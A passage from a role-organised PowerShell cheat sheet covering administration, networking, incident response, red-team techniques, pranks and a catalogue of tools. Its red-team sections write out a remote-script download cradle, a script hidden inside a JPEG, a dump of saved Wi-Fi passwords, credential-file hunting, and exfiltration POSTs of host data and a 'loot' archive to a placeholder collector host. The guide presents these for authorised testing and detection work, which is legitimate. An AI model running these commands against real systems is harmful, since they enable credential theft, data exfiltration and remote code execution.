FILE\n[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\\path\\app.exe')) | Set-Content payload.b64\n[IO.File]::WriteAllBytes('C:\\path\\out.exe', [Convert]::FromBase64String((Get-Content payload.b64 -Raw)))\n\n# Hex dump of bytes\n([IO.File]::ReadAllBytes('C:\\path\\file.bin') | ForEach-Object { $_.ToString('x2') }) -join ''\n\n# URL encode / decode\nAdd-Type -AssemblyName System.Web\n[Web.HttpUtility]::UrlEncode('a b&c=d'); [Web.HttpUtility]::UrlDecode('a%20b%26c%3Dd')\n```\n\n> Windows' `-EncodedCommand` wants **UTF-16LE** Base64, not UTF-8 — that variant lives in §25.\n\n## 7. Cryptography (encrypt / decrypt)\n\n**Who & why:** protect a file or a string at rest; admins secure backups, red-teamers protect loot, everyone should stop emailing plaintext secrets.\n\n**DPAPI — tie a secret to this user on this machine (no key to manage)**\n\n```powershell\n# Encrypt a string; only the same Windows user on the same PC can read it back\n$enc = ConvertTo-SecureString 'my-secret' -AsPlainText -Force | ConvertFrom-SecureString\n$enc | Set-Content secret.txt\n# Decrypt\n$sec = Get-Content secret.txt | ConvertTo-SecureString\n[Runtime.InteropServices.Marshal]::PtrToStringAuto(\n  [Runtime.InteropServices.Marshal]::SecureStringToBSTR($sec))\n```\n\n**AES — a file, with a passphrase you choose (portable between machines)**\n\n```powershell\nfunction Protect-File ($In,$Out,$Pass){\n  $aes=[Security.Cryptography.Aes]::Create()\n  $aes.Key=[Security.Cryptography.SHA256]::Create().ComputeHash([Text.Encoding]::UTF8.GetBytes($Pass))\n  $aes.GenerateIV(); $bytes=[IO.File]::ReadAllBytes($In)\n  $enc=$aes.CreateEncryptor().TransformFinalBlock($bytes,0,$bytes.Length)\n  [IO.File]::WriteAllBytes($Out,$aes.IV+$enc)                       # prepend the IV\n}\nfunction Unprotect-File ($In,$Out,$Pass){\n  $raw=[IO.File]::ReadAllBytes($In); $aes=[Security.Cryptography.Aes]::Create()\n  $aes.Key=[Security.Cryptography.SHA256]::Create().ComputeHash([Text.Encoding]::UTF8.GetBytes($Pass))\n  $aes.IV=$raw[0..15]\n  $dec=$aes.CreateDecryptor().TransformFinalBlock($raw,16,$raw.Length-16)\n  [IO.File]::WriteAllBytes($Out,$dec)\n}\nProtect-File   C:\\secret.docx C:\\secret.enc 'correct horse battery staple'\nUnprotect-File C:\\secret.enc  C:\\back.docx  'correct horse battery staple'\n```\n\n## 8. Hashing & Integrity\n\n**Who & why:** prove a file didn't change. Admins verify downloads; defenders match against known-bad lists; responders keep chain of custody.\n\n```powershell\nGet-FileHash .\\installer.exe -Algorithm SHA256\n(Get-FileHash .\\a.iso).Hash -eq 'PUT_EXPECTED_HASH_HERE'            # verify a download\n\n# Sweep a folder and flag anything whose hash is on your bad list (defender's quick IOC check)\n$bad = Get-Content .\\bad_hashes.txt\nGet-ChildItem C:\\Users -Recurse -File -ErrorAction SilentlyContinue |\n  Get-FileHash -Algorithm SHA256 | Where-Object Hash -in $bad\n```\n\n## 9. Compression (zip / unzip)\n\n**Who & why:** bundle logs, shrink a backup, pack files to move. Built in since PowerShell 5 — no 7-Zip needed.\n\n```powershell\nCompress-Archive -Path C:\\Logs\\* -DestinationPath C:\\logs.zip                 # zip\nCompress-Archive -Path C:\\Logs\\* -DestinationPath C:\\logs.zip -Update         # add to an existing zip\nExpand-Archive  -Path C:\\logs.zip -DestinationPath C:\\Restore                 # unzip\n\n# \"Zip last night's logs automatically\" — date-stamped, ready for a scheduled task (§3)\n$name = \"logs_{0:yyyyMMdd}.zip\" -f (Get-Date)\nCompress-Archive -Path C:\\Logs\\* -DestinationPath \"C:\\Archive\\$name\"\n```\n\n## 10. File Operations\n\n**Who & why:** the everyday verbs — read, write, copy, move, parse — plus the one everyone asks for: *find a file by name on a drive.*\n\n**Find a file by name (regex) on a given drive**\n\n```powershell\n# Simple wildcard\nGet-ChildItem D:\\ -Recurse -Filter *.kdbx -ErrorAction SilentlyContinue\n\n# Full regex on the file name, on one drive\nGet-ChildItem D:\\ -Recurse -File -ErrorAction SilentlyContinue |\n  Where-Object Name -match '(?i)pass(word)?.*\\.(txt|csv|xlsx)$' |\n  Select-Object FullName, Length, LastWriteTime\n```\n\n**Read, write, copy, move**\n\n```powershell\nGet-Content .\\file.txt -Raw                        # read whole file as one string\n'line one','line two' | Set-Content .\\out.txt       # write (overwrite)\n'appended' | Add-Content .\\out.txt                  # append\nCopy-Item .\\a.txt \\\\server\\share\\ -Force\nMove-Item .\\a.txt D:\\archive\\ ; Rename-Item .\\b.txt c.txt\nNew-Item -ItemType Directory .\\newfolder | Out-Null\n```\n\n**Parse structured data (CSV / JSON / XML)**\n\n```powershell\nImport-Csv .\\users.csv | Where-Object Dept -eq 'IT' | Select-Object Name, Email\nGet-Content .\\config.json -Raw | ConvertFrom-Json          # -> objects you can dot into\n@{ host='web01'; port=443 } | ConvertTo-Json | Set-Content .\\out.json\n[xml]$x = Get-Content .\\app.config ; $x.configuration.appSettings.add\n```\n\n---\n\n# 🌐 Part III — Networking\n\n*Wires and ports: see the network, then shape its traffic. Every block below is paired with its unblock.*\n\n## 11. Interfaces & IP Config\n\n**Who & why:** the first question on any box — what's my address, who's my gateway, which DNS am I using?\n\n```powershell\nGet-NetIPConfiguration                                  # the human-friendly summary\nGet-NetAdapter | Select-Object Name, Status, LinkSpeed, MacAddress\nGet-NetIPAddress | Where-Object AddressFamily -eq IPv4 | Select-Object InterfaceAlias, IPAddress, PrefixLength\nGet-NetRoute -DestinationPrefix '0.0.0.0/0' | Select-Object NextHop, InterfaceAlias   # default gateway\nGet-DnsClientServerAddress -AddressFamily IPv4 | Select-Object InterfaceAlias, ServerAddresses\nGet-NetIPAddress | Where-Object PrefixOrigin -eq Dhcp   # which addresses came from DHCP\n```\n\n## 12. Connections & Listening Ports\n\n**Who & why:** the modern `netstat`. The killer move is tying every socket to the **process** behind it.\n\n```powershell\n# Listening ports WITH the owning process — the one-liner defenders live on\nGet-NetTCPConnection -State Listen |\n  Select-Object LocalAddress, LocalPort,\n    @{n='Process';e={(Get-Process -Id $_.OwningProcess).ProcessName}}, OwningProcess |\n  Sort-Object LocalPort\n\n# Established outbound connections (where is this box talking to?)\nGet-NetTCPConnection -State Established |\n  Select-Object RemoteAddress, RemotePort,\n    @{n='Process';e={(Get-Process -Id $_.OwningProcess).ProcessName}}\n\nGet-NetUDPEndpoint | Select-Object LocalAddress, LocalPort, OwningProcess\n```\n\n## 13. Firewall Rules\n\n**Who & why:** read what the firewall actually allows before you trust it.\n\n```powershell\n# Enabled inbound ALLOW rules — the real attack surface\nGet-NetFirewallRule -Enabled True -Direction Inbound -Action Allow |\n  Select-Object DisplayName, Profile, Program\n\n# What ports does a rule open?\nGet-NetFirewallRule -DisplayName 'Remote Desktop*' | Get-NetFirewallPortFilter |\n  Select-Object Protocol, LocalPort\n```\n*(Turning the firewall on/off as a whole lives in §5.)*\n\n## 14. Block & Unblock IPs and Domains\n\n**Who & why:** stop a box from talking to a bad address — a noisy scanner, a C2 host, a time-wasting site. **Blocking a domain** means resolving it to its IPs and blocking those (DNS can return several, and they change, so re-run if needed).\n\n```powershell\n# --- Block / unblock an IP (both directions) ---\nNew-NetFirewallRule -DisplayName 'Block 203.0.113.10' -Direction Outbound -RemoteAddress 203.0.113.10 -Action Block\nNew-NetFirewallRule -DisplayName 'Block 203.0.113.10 in' -Direction Inbound  -RemoteAddress 203.0.113.10 -Action Block\n# undo — same section, so you never hunt for it:\nRemove-NetFirewallRule -DisplayName 'Block 203.0.113.10','Block 203.0.113.10 in'\n\n# --- Block / unblock a DOMAIN (resolve, then block the IPs) ---\n$ips = (Resolve-DnsName -Name 'bad.example.com' -Type A).IPAddress\nNew-NetFirewallRule -DisplayName 'Block bad.example.com' -Direction Outbound -RemoteAddress $ips -Action Block\n# undo:\nRemove-NetFirewallRule -DisplayName 'Block bad.example.com'\n```\n\n## 15. Shares & SMB\n\n**Who & why:** what this box offers the network, who's connected, and what they've got open.\n\n```powershell\nGet-SmbShare | Select-Object Name, Path, Description\nGet-SmbShareAccess -Name 'Share' | Select-Object AccountName, AccessRight, AccessControlType\nGet-SmbSession  | Select-Object ClientComputerName, ClientUserName, NumOpens   # who's connected now\nGet-SmbOpenFile | Select-Object ClientUserName, Path                            # files open over SMB\n\n# Map / unmap a network drive  (paired)\nNew-SmbMapping -LocalPath 'Z:' -RemotePath '\\\\server\\share'\nRemove-SmbMapping -LocalPath 'Z:' -Force\n```\n\n## 16. DNS & ARP\n\n**Who & why:** what has this host been resolving, and who are its local neighbours?\n\n```powershell\nGet-DnsClientCache | Select-Object Entry, Data, TimeToLive     # recent DNS lookups\nClear-DnsClientCache                                           # flush it\nGet-NetNeighbor -AddressFamily IPv4 | Select-Object IPAddress, LinkLayerAddress, State   # the ARP table\nResolve-DnsName microsoft.com -Type A                          # look up a name\n```\n\n## 17. Wi-Fi Profiles & Passwords\n\n**Who & why:** every network this machine has saved — and, for ones you're authorised to read, the stored key in plaintext.\n\n```powershell\nnetsh wlan show profiles                                       # saved networks\nnetsh wlan show profile name=\"MyWiFi\" key=clear               # one profile incl. its key\n\n# Dump every saved SSID and its password in one loop\n(netsh wlan show profiles) -match 'All User Profile' -replace '.*: ' | ForEach-Object {\n  $p = $_.Trim(); $key = (netsh wlan show profile name=\"$p\" key=clear) -match 'Key Content' -replace '.*: '\n  [pscustomobject]@{ SSID = $p; Password = ($key -join '') }\n}\n```\n\n## 18. Transfers, Web & APIs\n\n**Who & why:** pull a file, push a file, talk to a REST API — and, when you must, pull the plug on the network.\n\n```powershell\n# Download\nInvoke-WebRequest 'https://example.com/file.zip' -OutFile C:\\temp\\file.zip\nStart-BitsTransfer -Source 'https://example.com/big.iso' -Destination C:\\temp\\big.iso   # resumable\n\n# Upload a file\nInvoke-WebRequest 'https://example.com/upload' -Method Post -InFile C:\\temp\\report.pdf\nInvoke-RestMethod  'https://example.com/api/files' -Method Post -Form @{ file = Get-Item C:\\temp\\report.pdf }\n\n# REST API — get JSON back as objects, post JSON\n$me = Invoke-RestMethod 'https://api.github.com/users/octocat'\n$me.public_repos\nInvoke-RestMethod 'https://example.com/api' -Method Post -ContentType 'application/json' -Body (@{ name='web01' } | ConvertTo-Json)\n```\n\n**Cut off the internet completely** *(and bring it back — paired)*\n\n```powershell\nDisable-NetAdapter -Name '*' -Confirm:$false     # every adapter down — full network blackout\nEnable-NetAdapter  -Name '*' -Confirm:$false     # bring them all back\n# Softer: block all outbound at the firewall, then restore\nSet-NetFirewallProfile -Profile Domain,Public,Private -DefaultOutboundAction Block\nSet-NetFirewallProfile -Profile Domain,Public,Private -DefaultOutboundAction Allow\n```\n\n---\n\n# 🛡 Part IV — Blue Team\n\n*Watch, collect, respond. Know your controls, read your logs, grab the evidence, and act — in that order.*\n\n## 19. Security Posture & Controls Audit\n\n**Who & why:** before an incident, prove the defences are actually on. During one, spot what the attacker turned off.\n\n```powershell\n# Defender\nGet-MpComputerStatus | Select-Object AMServiceEnabled, RealTimeProtectionEnabled, AntivirusSignatureLastUpdated\nGet-MpPreference | Select-Object -ExpandProperty ExclusionPath       # exclusions = blind spots; audit them\nGet-MpThreatDetection | Select-Object -First 5 ThreatID, InitialDetectionTime\n\n# AMSI providers registered (defenders want these present)\nGet-ChildItem 'HKLM:\\Software\\Microsoft\\AMSI\\Providers' -ErrorAction SilentlyContinue\n\n# BitLocker, firewall, certs about to expire\nGet-BitLockerVolume | Select-Object MountPoint, VolumeStatus, ProtectionStatus\nGet-NetFirewallProfile | Select-Object Name, Enabled, DefaultInboundAction\nGet-ChildItem Cert:\\LocalMachine\\My | Where-Object NotAfter -lt (Get-Date).AddDays(30) | Select-Object Subject, NotAfter\n\n# Audit + PowerShell logging posture\nauditpol /get /category:*          # needs admin\nGet-ItemProperty 'HKLM:\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging' -ErrorAction SilentlyContinue\n```\n\n## 20. Logging, Auditing & Detection\n\n**Who & why:** the event log is the crime-scene tape. These are the IDs worth knowing by heart.\n\n```powershell\nGet-WinEvent -ListLog * | Where-Object RecordCount -gt 0 | Sort-Object RecordCount -Descending | Select-Object -First 10 LogName, RecordCount\n\n# The events that matter (FilterHashtable is fast; query the log, not a dump)\nGet-WinEvent -FilterHashtable @{LogName='Security'; Id=4625} -MaxEvents 20   # failed logons (brute force)\nGet-WinEvent -FilterHashtable @{LogName='Security'; Id=4624}                 # successful logons\nGet-WinEvent -FilterHashtable @{LogName='Security'; Id=4720}                 # account created\nGet-WinEvent -FilterHashtable @{LogName='Security'; Id=4732,4728}            # user added to a privileged group\nGet-WinEvent -FilterHashtable @{LogName='Security'; Id=4648}                 # explicit creds (lateral movement)\nGet-WinEvent -FilterHashtable @{LogName='Security'; Id=4688}                 # process creation (needs audit on)\nGet-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; Id=4104}  # script block logs\nGet-WinEvent -FilterHashtable @{LogName='System'; Id=7045}                   # service installed (persistence)\nGet-WinEvent -FilterHashtable @{LogName='Security'; Id=1102}                 # audit log CLEARED — big red flag\n```\n\n> **Cheat table:** 4625 failed logon · 4624 logon · 4720 user created · 4732/4728 added to admin group · 4648 explicit creds · 4688 process start · 4104 PS script block · 7045 service install · 4698 task created · 1102 log cleared. (Full table in Appendix C.)\n\n## 21. Collection — the Collector\n\n**Who & why:** when something's wrong, grab the facts *before* they change. This is the \"gather everything\" bundle — connected USB, drives, storage, software, a whole-host snapshot. *(The full, file-writing collector lives in Appendix A.)*\n\n```powershell\n# Connected USB devices (present now) + the history of what was ever plugged in\nGet-PnpDevice -Class USB -PresentOnly | Select-Object FriendlyName, Status, InstanceId\nGet-ChildItem 'HKLM:\\SYSTEM\\CurrentControlSet\\Enum\\USBSTOR' -ErrorAction SilentlyContinue |\n  ForEach-Object { Get-ChildItem $_.PSPath } | Select-Object -ExpandProperty PSChildName  # USB-storage history\n\n# Drives, storage, utilization\nGet-Volume | Select-Object DriveLetter, FileSystemLabel, FileSystem,\n  @{n='FreeGB';e={[math]::Round($_.SizeRemaining/1GB,1)}}, @{n='SizeGB';e={[math]::Round($_.Size/1GB,1)}}\nGet-PhysicalDisk | Select-Object FriendlyName, MediaType, @{n='GB';e={[math]::Round($_.Size/1GB)}}, HealthStatus\n\n# Installed software (same registry sweep as §1) — for CVE cross-reference\nGet-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*' |\n  Where-Object DisplayName | Select-Object DisplayName, DisplayVersion, Publisher\n\n# A quick host snapshot to the screen (expand into a folder dump — see Appendix A)\n[pscustomobject]@{\n  Host=$env:COMPUTERNAME; User=$env:USERNAME; When=(Get-Date)\n  LoggedOn=(query user); Listening=(Get-NetTCPConnection -State Listen).Count\n}\n```\n\n## 22. Incident Response\n\n**Who & why:** a calm order of operations — scope it, contain it, hunt it, remove it. (Pre-incident hardening is in §5; deep eradication scripts in Appendix A.)\n\n```powershell\n# --- Scope: what's happening right now ---\nquery user\nGet-NetTCPConnection -State Established | Select-Object RemoteAddress, RemotePort, OwningProcess\nGet-CimInstance Win32_Process | Where-Object { -not $_.ExecutablePath } | Select-Object ProcessId, Name  # no path = fileless/injected\n\n# --- Contain: isolate without rebooting (block all outbound EXCEPT the analyst) ---\nNew-NetFirewallRule -DisplayName 'IR-Isolate-Out' -Direction Outbound -Action Block -RemoteAddress Any\nNew-NetFirewallRule -DisplayName 'IR-Allow-Analyst' -Direction Outbound -Action Allow -RemoteAddress 10.0.0.5\nStop-Process -Id <pid> -Force                    # kill a known-bad process (after collecting evidence)\nDisable-LocalUser -Name 'compromised'            # freeze a local account (domain: Disable-ADAccount)\n# undo isolation once clean:\nRemove-NetFirewallRule -DisplayName 'IR-Isolate-Out','IR-Allow-Analyst'\n\n# --- Hunt: find the attacker's traces ---\nGet-ChildItem C:\\ -Recurse -File -ErrorAction SilentlyContinue |\n  Where-Object LastWriteTime -gt (Get-Date).AddHours(-72)      # recently written files\n# encoded PowerShell hiding in Run keys:\nGet-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' |\n  Get-Member -MemberType NoteProperty | Where-Object { (Get-ItemPropertyValue 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' $_.Name) -match 'enc|-e |FromBase64' }\n\n# --- Eradicate: remove persistence (after documenting it) ---\nRemove-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'EvilKey'\nUnregister-ScheduledTask -TaskName 'EvilTask' -Confirm:$false\nStop-Service 'EvilSvc' -Force; sc.exe delete 'EvilSvc'\n```\n\n---\n\n# 🗡 Part V — Red Team\n\n*Recon, access, keep, take. Authorised engagements only — every command here is also one a defender needs to recognise. Much of this is **noisy**: modern EDR watches for exactly these moves.*\n\n## 23. Enumeration & Footprinting\n\n**Who & why:** you've landed on a box. Where are you, who are you, and how do you go up and out?\n\n```powershell\n# Am I elevated? What privileges do I hold?\nwhoami /priv\n([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators')\n\n# Sandbox / VM detection — am I being watched?\n(Get-CimInstance Win32_ComputerSystem).Model          # 'Virtual Machine', 'VMware', 'VirtualBox' = VM\n(Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory/1GB   # tiny RAM + 1-2 cores = likely sandbox\n\n# Active Directory (needs RSAT or a domain-joined box)\nGet-ADDomain; Get-ADDomainController -Filter *\nGet-ADUser -Filter * -Properties LastLogonDate | Select-Object Name, Enabled, LastLogonDate\nGet-ADGroupMember 'Domain Admins'                      # the crown jewels\nGet-ADComputer -Filter * | Select-Object Name, OperatingSystem\n\n# Kerberoast surface — accounts with an SPN can have their TGS cracked offline\nGet-ADUser -Filter {ServicePrincipalName -like '*'} -Properties ServicePrincipalName |\n  Select-Object Name, ServicePrincipalName\n# Defenders: watch Event 4769 with RC4 (0x17) encryption — the Kerberoast fingerprint.\n\n# Local privesc surface\nGet-CimInstance Win32_Service | Where-Object { $_.PathName -match '^[^\"].*\\s.*\\.exe' -and $_.PathName -notmatch '^\"' } |\n  Select-Object Name, PathName                          # unquoted service paths\nGet-ItemProperty 'HKLM:\\Software\\Policies\\Microsoft\\Windows\\Installer' -Name AlwaysInstallElevated -ErrorAction SilentlyContinue\n```\n\n## 24. Credentials & Secrets\n\n**Who & why:** the fastest path forward is a password someone already left lying around. Defenders: these are the spots to lock down.\n\n```powershell\n# Windows Credential Manager\ncmdkey /list\nGet-StoredCredential 2>$null    # if the CredentialManager module is present\n\n# Registry spots that hold secrets in the clear\nGet-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon' |\n  Select-Object DefaultUserName, DefaultPassword        # autologon, if set\nGet-ChildItem 'HKCU:\\Software\\SimonTatham\\PuTTY\\Sessions' -ErrorAction SilentlyContinue   # saved PuTTY sessions\n\n# WDigest — if UseLogonCredential = 1, plaintext creds sit in LSASS (harden to 0, see §5)\nGet-ItemProperty 'HKLM:\\System\\CurrentControlSet\\Control\\SecurityProviders\\WDigest' -Name UseLogonCredential -ErrorAction SilentlyContinue\n\n# SSH keys and config left on disk\nGet-ChildItem $env:USERPROFILE\\.ssh -ErrorAction SilentlyContinue\nGet-ChildItem C:\\ -Include id_rsa,*.ppk,*.pem -Recurse -ErrorAction SilentlyContinue\n\n# Files that commonly leak creds, grepped for secrets\nGet-ChildItem C:\\ -Include *.config,*.ini,*.xml,*.txt -Recurse -ErrorAction SilentlyContinue |\n  Select-String -Pattern 'password\\s*=|pwd=|api[_-]?key' -List | Select-Object Path, Line\n```\n*(Saved Wi-Fi passwords are in §17.)*\n\n## 25. Payloads & Obfuscation\n\n**Who & why:** package and move code. These are the mechanics defenders detect — understanding them is how you write the detection.\n\n```powershell\n# Base64 of a command the way Windows wants it: UTF-16LE (NOT the UTF-8 of §6)\n$cmd = \"Write-Host 'hello'\"\n$enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($cmd))\npowershell -EncodedCommand $enc        # defenders: -enc / -e on a command line is a classic red flag\n\n# Drop an executable to disk (download-cradle pattern — heavily monitored)\nInvoke-WebRequest 'https://example.com/tool.exe' -OutFile \"$env:TEMP\\tool.exe\"\n# fileless variant — run in memory, nothing written:\nIEX (Invoke-WebRequest 'https://example.com/script.ps1' -UseBasicParsing).Content\n\n# Hide a script inside an image (simple stego: append bytes after a valid JPEG)\n$img = [IO.File]::ReadAllBytes('cat.jpg'); $pay = [Text.Encoding]::UTF8.GetBytes((Get-Content payload.ps1 -Raw))\n[IO.File]::WriteAllBytes('cat_stego.jpg', $img + [Text.Encoding]::ASCII.GetBytes('###') + $pay)   # still opens as a cat\n# recover: read after the '###' marker, decode, run.\n\n# Delayed / timed execution (sleep, or a one-off scheduled task from §3)\nStart-Sleep -Seconds 300; IEX $payload\n```\n\n> For real obfuscation research, see **Invoke-Obfuscation** and **AMSITrigger** in the Arsenal. Obfuscation hides *syntax*, not *behaviour* — script-block logging (§5) still catches the deobfuscated result.\n\n## 26. Exfiltration\n\n**Who & why:** get data out. Loud and logged — shown so blue teams can spot the pattern (big POSTs to odd hosts).\n\n```powershell\n# POST host info to a URL (a beacon / check-in)\n$info = @{ host=$env:COMPUTERNAME; user=$env:USERNAME; ip=(Get-NetIPAddress -AddressFamily IPv4).IPAddress } | ConvertTo-Json\nInvoke-RestMethod 'https://collector.example.com/in' -Method Post -ContentType 'application/json' -Body $info\n\n# Upload a file (optionally zip + encrypt first — §9 and §7)\nInvoke-WebRequest 'https://collector.example.com/up' -Method Post -InFile C:\\loot\\dump.zip\n\n# Exfil over DNS (tiny, slow, slips past weak egress filtering) — chunk base32 into subdomain labels\n# Resolve-DnsName \"$chunk.exfil.example.com\"\n```\n\n## 27. Shells & Lateral Movement\n\n**Who & why:** run commands on the *next* box. PowerShell Remoting is the sanctioned way; attackers abuse the same channel.\n\n```powershell\n# One-to-one and one-to-many remoting (WinRM)\nEnter-PSSession -ComputerName web01 -Credential (Get-Credential)\nInvoke-Command -ComputerName web01,web02 -ScriptBlock { Get-Process lsass }\n$s = New-PSSession -ComputerName web01; Invoke-Command -Session $s -ScriptBlock { whoami }\n\n# WMI / CIM as an alternative execution channel\nInvoke-CimMethod Win32_Process -MethodName Create -Arguments @{ CommandLine='cmd /c whoami > C:\\out.txt' } -ComputerName web01\n```\n\n> Reverse/bind shells and file transfer over raw sockets are **Powercat** territory — see the Arsenal and Appendix B.\n\n---\n\n# 🎭 Part VI — Prankster\n\n*Harmless mischief. These are the gentle cousins of Part V — same cmdlets, zero damage.*\n\n> **Consent only.** Run these on **your own** machine, or on a friend's who has said yes. A wallpaper swap is a laugh; a confused colleague filing a ticket is not. Nothing here deletes, encrypts, or locks anything.\n\n## 28. Desktop Gags\n\n**Make the PC talk**\n\n```powershell\nAdd-Type -AssemblyName System.Speech\n(New-Object System.Speech.Synthesis.SpeechSynthesizer).Speak('I am watching you... just kidding')\n```\n\n**Swap the wallpaper — and put it back** *(paired: save the original first)*\n\n```powershell\n$old = (Get-ItemProperty 'HKCU:\\Control Panel\\Desktop' -Name WallPaper).WallPaper   # remember it\nAdd-Type @\"\nusing System.Runtime.InteropServices;\npublic class Wp { [DllImport(\"user32.dll\")] public static extern int SystemParametersInfo(int a,int u,string p,int w); }\n\"@\n[Wp]::SystemParametersInfo(20, 0, 'C:\\prank\\surprise.jpg', 3)    # set the gag\n[Wp]::SystemParametersInfo(20, 0, $old, 3)                       # restore the original\n```\n\n**The classics (from the [sampleps](https://github.com/offport/sampleps) collection)**\n\n```powershell\nStart-Process 'https://www.youtube.com/watch?v=dQw4w9WgXcQ'      # open a... video\n# Make Notepad type a message, say hello aloud, or drop a duck on the desktop:\n# Open-YouTube.ps1 · Notepad-HelloWorld.ps1 · Speak-HelloWorld.ps1 · Download-Duck.ps1\n```\n\n```powershell\n# Download a duck to the desktop (the sampleps house special)\n$dst = Join-Path ([Environment]::GetFolderPath('Desktop')) 'duck.png'\nInvoke-WebRequest 'https://raw.githubusercontent.com/twitter/twemoji/master/assets/72x72/1f986.png' -OutFile $dst\n```\n\n---\n\n# 📓 The Arsenal — PowerShell Tools, Catalogued\n\nReal tools people reach for, grouped by the same six hats. ✅ = actively maintained, ⚠️ = unmaintained / archived (still useful to read, riskier to run, and more likely to trip AV). *Statuses last checked December 2026 — always confirm on the project page.*\n\n## 29. Admin tools\n\n| Tool | What it does | Status | Where |\n| --- | --- | --- | --- |\n| PSWindowsUpdate | Manage Windows Update from PowerShell | ✅ | [PSGallery](https://www.powershellgallery.com/packages/PSWindowsUpdate) |\n| dbatools | 500+ cmdlets for SQL Server admin | ✅ | [dbatools.io](https://dbatools.io) |\n| ImportExcel | Read/write real `.xlsx` without Excel installed | ✅ | [dfinke/ImportExcel](https://github.com/dfinke/ImportExcel) |\n| PSReadLine | The rich console editing/history you already use | ✅ | [PowerShell/PSReadLine](https://github.com/PowerShell/PSReadLine) |\n| Microsoft.PowerShell.PSResourceGet | The modern module/package manager | ✅ | [PowerShell/PSResourceGet](https://github.com/PowerShell/PSResourceGet) |\n\n## 30. Networking tools\n\n| Tool | What it does | Status | Where |\n| --- | --- | --- | --- |\n| Posh-SSH | SSH, SCP and SFTP from PowerShell | ✅ | [darkoperator/Posh-SSH](https://github.com/darkoperator/Posh-SSH) |\n| Test-NetConnection | Built-in: ping, port test, traceroute | ✅ | built in |\n| PSnmap | Parallel ping + port sweep of a subnet | ⚠️ | [EliteLoser/PSnmap](https://github.com/EliteLoser/PSnmap) |\n| Powercat | PowerShell netcat — shells, port scan, transfer | ⚠️ ~2016 | [besimorhino/powercat](https://github.com/besimorhino/powercat) |\n\n## 31. Blue-team tools\n\n| Tool | What it does | Status | Where |\n| --- | --- | --- | --- |\n| DeepBlueCLI | Threat hunting straight from Windows event logs | ✅ | [sans-blue-team/DeepBlueCLI](https://github.com/sans-blue-team/DeepBlueCLI) |\n| PSGumshoe | Live endpoint data collection for IR/hunting | ✅ | [PSGumshoe/PSGumshoe](https://github.com/PSGumshoe/PSGumshoe) |\n| Hawk | Microsoft 365 / Entra incident-response gathering | ✅ | [T0pCyber/Hawk](https://github.com/T0pCyber/Hawk) |\n| Kansa | Modular IR collection across many hosts | ⚠️ | [davehull/Kansa](https://github.com/davehull/Kansa) |\n| PowerForensics | Raw NTFS/forensic artifact access | ⚠️ | [Invoke-IR/PowerForensics](https://github.com/Invoke-IR/PowerForensics) |\n\n## 32. Red-team tools\n\n| Tool | What it does | Status | Where |\n| --- | --- | --- | --- |\n| Empire | Full PowerShell/Python C2 framework | ✅ v7.1.0 | [BC-SECURITY/Empire](https://github.com/BC-SECURITY/Empire) |\n| BloodHound CE + SharpHound | Map Active Directory attack paths | ✅ v9.10 / v2.18 | [SpecterOps/BloodHound](https://github.com/SpecterOps/BloodHound) |\n| Rubeus | Kerberos abuse (roast, pass-the-ticket) | ✅ | [GhostPack/Rubeus](https://github.com/GhostPack/Rubeus) |\n| NetExec (nxc) | Network exec / lateral movement — the CrackMapExec successor | ✅ v1.5 | [Pennyw0rth/NetExec](https://github.com/Pennyw0rth/NetExec) |\n| Inveigh | LLMNR/NBNS/mDNS spoofing + capture | ✅ | [Kevin-Robertson/Inveigh](https://github.com/Kevin-Robertson/Inveigh) |\n| PowerSploit (PowerView / PowerUp) | AD recon & local privesc (reference classic) | ⚠️ archived 2021 | [PowerShellMafia/PowerSploit](https://github.com/PowerShellMafia/PowerSploit) |\n| Nishang | Offensive PowerShell script library | ⚠️ ~2018 | [samratashok/nishang](https://github.com/samratashok/nishang) |\n| Invoke-Obfuscation | PowerShell obfuscation research | ⚠️ ~2018 | [danielbohannon/Invoke-Obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation) |\n| AMSITrigger | Find what in a script trips AMSI | ✅ | [RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger) |\n\n## 33. Prankster tools\n\n| Tool | What it does | Status | Where |\n| --- | --- | --- | --- |\n| sampleps | One-trick fun scripts: open YouTube, speak, type in Notepad, fetch a duck | ✅ | [offport/sampleps](https://github.com/offport/sampleps) |\n| BurntToast | Fire real Windows toast notifications (gags or alerts) | ✅ | [Windos/BurntToast](https://github.com/Windos/BurntToast) |\n\n---\n\n# Appendices\n\n## Appendix A — Long Scripts & Collectors\n\nThe big scripts, kept out of the quick-lookup sections. **The host collector** — writes a full snapshot to a dated folder (the full version of §21):\n\n```powershell\n# Collect-Host.ps1 — a point-in-time snapshot for inventory or incident response.\n$out = \"C:\\Collect\\$env:COMPUTERNAME-$(Get-Date -f yyyyMMdd-HHmmss)\"\nNew-Item -ItemType Directory $out -Force | Out-Null\n\nGet-ComputerInfo                                   | Export-Clixml \"$out\\system.xml\"\nGet-LocalUser                                      | Export-Csv \"$out\\users.csv\" -NoTypeInformation\nGet-LocalGroupMember Administrators                | Export-Csv \"$out\\admins.csv\" -NoTypeInformation\nGet-Process | Select-Object Name,Id,Path,Company   | Export-Csv \"$out\\processes.csv\" -NoTypeInformation\nGet-CimInstance Win32_Process | Select-Object ProcessId,Name,CommandLine | Export-Csv \"$out\\cmdlines.csv\" -NoTypeInformation\nGet-Service | Select-Object Name,Status,StartType  | Export-Csv \"$out\\services.csv\" -NoTypeInformation\nGet-ScheduledTask | Select-Object TaskName,TaskPath,State | Export-Csv \"$out\\tasks.csv\" -NoTypeInformation\nGet-NetTCPConnection | Select-Object LocalAddress,LocalPort,RemoteAddress,RemotePort,State,OwningProcess | Export-Csv \"$out\\netstat.csv\" -NoTypeInformation\nGet-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*' |\n  Where-Object DisplayName | 